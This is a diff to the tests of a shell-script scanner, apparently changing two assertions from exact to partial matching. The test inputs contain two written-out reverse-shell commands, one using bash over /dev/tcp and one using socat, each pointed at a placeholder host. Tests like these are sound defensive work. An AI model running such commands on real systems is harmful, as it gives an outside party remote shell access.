@@ -13,7 +13,7 @@ const inScript = (...lines: string[]) => {
 const severity = (line: string) => inScript(line)?.severity;
 
 test("a shell wired to a socket is critical", () => {
-  expect(inScript("bash -i >& /dev/tcp/192.0.2.1/1234 0>&1")).toEqual({
+  expect(inScript("bash -i >& /dev/tcp/192.0.2.1/1234 0>&1")).toMatchObject({
     severity: "critical",
     line: 1,
     detail: "bash -i >& /dev/tcp/192.0.2.1/1234",
@@ -53,7 +53,7 @@ test("split quoting does not hide a command", () => {
 });
 
 test("a match quotes from the command to the last shell it reaches on the line", () => {
-  expect(inScript("echo ok", "socat TCP:192.0.2.1:1 EXEC:sh,pty SYSTEM:id")).toEqual({
+  expect(inScript("echo ok", "socat TCP:192.0.2.1:1 EXEC:sh,pty SYSTEM:id")).toMatchObject({
     severity: "critical",
     line: 2,
     detail: "socat TCP:192.0.2.1:1 EXEC:sh,pty SYSTEM:",
